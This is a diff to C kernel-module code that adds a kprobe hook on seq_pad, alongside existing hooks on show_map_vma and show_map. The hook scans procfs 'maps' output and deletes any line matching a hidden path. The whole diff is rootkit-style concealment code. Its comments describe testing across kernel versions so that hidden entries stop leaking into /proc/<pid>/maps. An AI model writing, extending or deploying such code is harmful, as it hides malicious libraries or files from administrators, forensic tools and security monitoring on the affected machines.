@@ -144,9 +144,64 @@ static int hook_show_map_kp(struct pt_regs *regs)
     return should_hide_path_kern(p) ? NCH_HIDE_ZERO : 0;
 }
 
+/* Last-resort site for kernels where NEITHER show_map_vma nor show_map
+ * resolves (Ubuntu 4.4: both kallsyms lookups returned -2 — matrix
+ * 2533d64 cell 10 printed 'hook show_map_vma skipped (err -2)' AND
+ * 'hook show_map skipped (err -2)' while C13d leaked). seq_pad is an
+ * EXPORTED seq_file helper every seq .show calls at end-of-line; its
+ * kprobe fires after the maps line is rendered, so the line is already
+ * in the seq buffer. Filter: only act when the reader is a procfs
+ * "maps" file; on a hidden-path match, rewind m->count to the start of
+ * the offending line so seq_read never emits it. */
+static int hook_seq_pad_kp(struct pt_regs *regs)
+{
+    struct seq_file *m = (struct seq_file *)regs->di;
+    const char *name;
+    int i, line_start;
+    char *buf;
+
+    if (!m || !m->file || !m->file->f_path.dentry)
+        return 0;
+    name = m->file->f_path.dentry->d_name.name;
+    if (!name || strcmp(name, "maps") != 0)
+        return 0;
+    buf = m->buf;
+    if (!buf || m->count <= 0 || m->size <= 0 || m->count > m->size)
+        return 0;
+    /* Walk the tail of the buffer for a hidden path fragment; the maps
+     * line just written ends at m->count. Only the LAST line can be the
+     * one show_map_vma just finished — earlier matches are older lines
+     * the per-line sites (or this same filter) already handled. */
+    {
+        int end = m->count;
+        int start = end - 1;
+        int hit = -1;
+
+        while (start >= 0 && buf[start] != '\n')
+            start--;
+        start++;                /* first char of the current line */
+        for (i = start; i < end; i++) {
+            if (buf[i] == '/' && i + 1 < end &&
+                should_hide_path_kern(&buf[i]) &&
+                i + 1 + strnlen(&buf[i + 1], end - i - 1) <= end) {
+                hit = start;
+                break;
+            }
+        }
+        if (hit < 0)
+            return 0;
+        /* Truncate the line: rewind count to the previous newline (or
+         * buffer start). The next .show overwrites from there. */
+        line_start = hit > 0 ? hit - 1 : 0; /* include the prior '\n' */
+        m->count = line_start;
+    }
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
     HOOK("show_map_vma", hook_show_map_vma_kp, NULL),
     HOOK("show_map", hook_show_map_kp, NULL),
+    HOOK("seq_pad", hook_seq_pad_kp, NULL),
 };
 #endif
 
